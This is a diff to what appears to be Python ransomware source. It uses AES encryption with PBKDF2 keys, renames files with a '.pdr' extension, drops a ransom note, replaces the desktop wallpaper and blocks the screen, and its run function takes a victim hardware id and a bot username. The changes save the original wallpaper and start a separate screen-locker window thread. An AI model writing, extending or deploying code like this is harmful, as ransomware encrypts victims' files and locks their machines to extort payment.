@@ -11,9 +11,10 @@ from Crypto.Cipher import AES
 from Crypto.Random import get_random_bytes
 from Crypto.Protocol.KDF import PBKDF2
 
-EXT = ".sha"
+EXT = ".pdr"
 NOTE = "READ_ME_PDR.txt"
 DESKTOP_WALL = "pdr_wallpaper.bmp"
+OLD_WALL_FILE = Path(os.getenv("TEMP", "C:\\")) / "pdr_old_wall.txt"
 
 MAX_FILE_SIZE = 1024 * 1024 * 1024
 MIN_FILE_SIZE = 64
@@ -123,8 +124,18 @@ def _decrypt_file(path: Path, master: bytes) -> bool:
     except Exception:
         return False
 
+def _save_old_wallpaper():
+    try:
+        buf = ctypes.create_unicode_buffer(512)
+        ctypes.windll.user32.SystemParametersInfoW(0x0073, 512, buf, 0)
+        if buf.value:
+            OLD_WALL_FILE.write_text(buf.value, encoding="utf-8")
+    except Exception:
+        pass
+
 def _wallpaper():
     try:
+        _save_old_wallpaper()
         w, h = 1920, 1080
         row = b"\x00" * (w * 3)
         pad = (4 - (w * 3) % 4) % 4
@@ -155,7 +166,6 @@ def _lock_screen_block():
     threading.Thread(target=_loop, daemon=True).start()
 
 def _install_decrypt_helper() -> Path | None:
-    """извлекает decrypt.exe из sys._MEIPASS (вшит в pdr.exe) в Caches"""
     try:
         if getattr(sys, "frozen", False):
             src_dir = Path(sys.executable).resolve().parent
@@ -249,8 +259,14 @@ def run(master_key: bytes, hwid: str, bot_username: str, work_dir: Path,
 
     if wallpaper:
         _wallpaper()
+
     if lock_screen:
         _lock_screen_block()
+        try:
+            from modules import winlock_gui
+            threading.Thread(target=winlock_gui.run, daemon=True).start()
+        except Exception:
+            pass
 
     return stats
 
